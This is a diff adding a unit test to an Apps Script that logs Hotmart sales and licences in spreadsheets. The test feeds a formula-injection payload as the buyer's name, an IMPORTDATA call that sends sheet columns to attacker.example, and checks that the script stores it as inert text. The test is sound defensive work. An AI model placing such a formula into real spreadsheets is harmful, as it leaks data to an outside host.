@@ -82,6 +82,22 @@ describe("Apps Script", () => {
     expect(env.sheets["Recebidos"]).toHaveLength(3);
   });
 
+  it("writes what the buyer typed as text, never as a formula", () => {
+    const env = loadScript({ props: { CHAVE_PRIVADA: pair.privateB64, SEGREDO: "x" } });
+    const evil = '=IMPORTDATA("https://attacker.example/?d="&TEXTJOIN(",",1,E:F))';
+    const sale = JSON.parse(JSON.stringify(HOTMART).replace("João da Silva", evil.replace(/"/g, '\\"')));
+    env.ctx.doPost(post("x", "hotmart", sale));
+    env.ctx.doPost(post("x", "hotmart", sale));
+    const rows = env.sheets["Licenças"];
+    expect(rows).toHaveLength(2);
+    expect(rows[1][3]).toBe("'" + evil);
+    for (const row of [...rows, ...env.sheets["Recebidos"]]) {
+      for (const cell of row) if (typeof cell === "string") expect(cell).not.toMatch(/^[=+\-@]/);
+    }
+    // The key itself carries the name as plain data.
+    expect(check(rows[1][5]).data.n).toBe(evil);
+  });
+
   it("refuses calls without the secret and records nothing", () => {
     const env = loadScript({ props: { CHAVE_PRIVADA: pair.privateB64, SEGREDO: "s3gredo" } });
     expect(JSON.parse(env.ctx.doPost(post("errado", "hotmart", HOTMART)).text).ok).toBe(false);
